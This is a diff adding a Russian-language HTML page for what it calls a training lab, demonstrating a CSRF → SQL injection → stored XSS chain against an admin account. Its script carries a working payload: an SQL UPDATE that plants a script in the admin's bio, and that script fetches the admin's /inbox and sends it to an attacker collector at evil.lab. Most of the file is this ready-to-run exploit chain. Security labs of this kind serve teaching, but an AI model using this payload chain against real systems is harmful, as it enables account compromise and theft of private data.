@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="utf-8">
+  <title>Chain: CSRF → SQLi → Stored XSS</title>
+  <link rel="stylesheet" href="/static/style.css">
+</head>
+<body>
+  <div class="container">
+    <h1>Цепочка: CSRF → SQLi → Stored XSS → админ</h1>
+    <div class="warn">⚠️ Учебная лаба. Войди как <code>user/user123</code>.</div>
+    <div class="card">
+      <p>Кнопка отправит top-level GET на <code>target.lab/profile?bio=...</code>
+         с SQLi-payload'ом. SQLi запишет в <code>bio</code> админа XSS,
+         который сработает, когда админ-бот откроет <code>/admin</code>.</p>
+      <button id="go">Активировать цепочку</button>
+    </div>
+    <p><a href="/log">Лог collector'а →</a></p>
+  </div>
+  <script>
+    const payload = "x'; UPDATE users SET bio='<script>fetch(`/inbox`).then(r=>r.text()).then(t=>new Image().src=`http://evil.lab/collect?f=`+encodeURIComponent(t))<\/script>' WHERE username='admin';--";
+    document.getElementById('go').addEventListener('click', () => {
+      location.href = 'http://target.lab/profile?bio=' + encodeURIComponent(payload);
+    });
+  </script>
+</body>
+</html>
